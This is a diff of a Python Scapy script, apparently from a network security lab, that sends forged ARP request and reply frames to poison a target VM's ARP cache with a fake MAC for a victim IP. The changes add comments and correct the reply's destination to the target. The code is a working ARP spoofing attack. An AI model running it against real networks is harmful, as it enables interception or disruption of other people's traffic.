@@ -13,8 +13,8 @@ sendp(pkt)
 # arp -an
 from scapy.all import *
 
-VM_A_IP = "10.0.2.6"  # Target
-VM_A_MAC = "08:00:27:84:5e:b9"
+VM_A_IP = "10.0.2.6"  # Target will poison this machine arp cache
+VM_A_MAC = "08:00:27:84:5e:b9" # Target will poison this machine arp cache
 VICTIM_IP = "10.0.2.99"
 FAKE_MAC = "aa:bb:cc:dd:ee:ff"
 
@@ -28,7 +28,7 @@ arp = ARP()
 arp.psrc = VICTIM_IP  # source IP
 arp.hwsrc = FAKE_MAC  # source MAC
 arp.pdst = VM_A_IP
-arp.op = 1
+arp.op = 1            # ARP request
 frame = ether / arp
 sendp(frame)
 
@@ -71,7 +71,7 @@ ether.src = FAKE_MAC
 arp = ARP()
 arp.psrc = VICTIM_IP
 arp.hwsrc = FAKE_MAC
-arp.pdst = VICTIM_IP
+arp.pdst = VM_A_IP
 arp.hwdst = VM_A_MAC
 arp.op = 2
 frame = ether / arp
